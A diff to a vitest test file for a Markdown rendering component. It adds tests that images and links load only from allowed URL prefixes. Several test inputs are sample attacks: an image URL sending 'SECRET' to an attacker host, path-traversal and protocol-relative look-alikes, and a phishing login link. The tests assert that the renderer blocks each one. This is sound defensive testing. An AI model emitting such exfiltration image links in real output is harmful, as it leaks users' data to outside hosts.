@@ -2,6 +2,7 @@ import { html, signal } from "@c9up/aurora";
 import { afterEach, describe, expect, it } from "vitest";
 import {
 	Markdown,
+	type MarkdownProps,
 	parseMarkdown,
 	parseMarkdownInline,
 } from "../../src/molecules/Markdown.js";
@@ -16,10 +17,7 @@ afterEach(() => {
 	document.body.innerHTML = "";
 });
 
-function render(
-	text: string,
-	extra: { parseIncompleteMarkdown?: boolean } = {},
-) {
+function render(text: string, extra: Omit<MarkdownProps, "children"> = {}) {
 	const view = mount(Markdown({ children: text, ...extra }));
 	const root = view.host.querySelector<HTMLElement>("[data-slot='markdown']");
 	if (root === null) throw new Error("no markdown root");
@@ -328,6 +326,59 @@ describe("Markdown safety", () => {
 		expect(root.querySelector("p")?.textContent).toBe("Pictures: pixel x");
 	});
 
+	it("loads an image with no referrer", () => {
+		const { root } = render("![chart](https://img.test/chart.png)");
+		expect(root.querySelector("img")?.getAttribute("referrerpolicy")).toBe(
+			"no-referrer",
+		);
+	});
+
+	it("loads images only from the allowed prefixes, keeping a refused one's alt text", () => {
+		const { root } = render(
+			[
+				"![leak](https://attacker.test/pixel.png?leak=SECRET)",
+				"![cdn](https://cdn.test/img/a.png)",
+				"![look-alike](https://cdn.test/imgevil/a.png)",
+				"![climb](https://cdn.test/img/../private/a.png)",
+				"![network](//attacker.test/img/a.png)",
+				"![own](/logo.png)",
+			].join(" "),
+			{ allowedImagePrefixes: ["https://cdn.test/img", "/"] },
+		);
+		expect(
+			[...root.querySelectorAll("img")].map((img) => img.getAttribute("src")),
+		).toEqual(["https://cdn.test/img/a.png", "/logo.png"]);
+		expect(root.textContent).toContain("leak");
+		expect(root.textContent).not.toContain("SECRET");
+		expect(root.textContent).toContain("look-alike");
+		expect(root.textContent).toContain("climb");
+		expect(root.textContent).toContain("network");
+	});
+
+	it("resolves relative URLs and prefixes against defaultOrigin", () => {
+		const { root } = render(
+			"![own](/logo.png) ![other](https://other.test/a.png)",
+			{
+				allowedImagePrefixes: ["https://app.test/"],
+				defaultOrigin: "https://app.test",
+			},
+		);
+		expect(
+			[...root.querySelectorAll("img")].map((img) => img.getAttribute("src")),
+		).toEqual(["/logo.png"]);
+	});
+
+	it("links only to the allowed prefixes, keeping mailto: and a refused link's text", () => {
+		const { root } = render(
+			"[docs](https://docs.test/guide) [phish](https://evil.test/login) [mail](mailto:a@b.test) <https://evil.test/x>",
+			{ allowedLinkPrefixes: ["https://docs.test/"] },
+		);
+		expect(
+			[...root.querySelectorAll("a")].map((link) => link.getAttribute("href")),
+		).toEqual(["https://docs.test/guide", "mailto:a@b.test"]);
+		expect(root.querySelector("p")?.textContent).toContain("phish");
+	});
+
 	it("sets no style attribute anywhere", () => {
 		const { root } = render(
 			"# H\n\n**b** `c` [l](https://a.test)\n\n```js\nx\n```\n\n| a |\n| - |\n| b |\n\n- [x] t\n\n> q\n\n ![i](/i.png)",
@@ -514,6 +565,22 @@ describe("Reasoning through Markdown", () => {
 		expect(inner?.textContent).toBe(
 			"Install takes **38s**.\n\nThe cache never hits.",
 		);
+		view.dispose();
+	});
+
+	it("hands the allowed image prefixes to the Markdown", () => {
+		const view = mount(
+			Reasoning({
+				defaultOpen: true,
+				children: () =>
+					html`${ReasoningTrigger()}${ReasoningContent({
+						children: "See ![leak](https://attacker.test/p.png?q=SECRET)",
+						allowedImagePrefixes: ["/"],
+					})}`,
+			}),
+		);
+		expect(view.host.querySelector("img")).toBeNull();
+		expect(view.host.textContent).toContain("See leak");
 		view.dispose();
 	});
 });
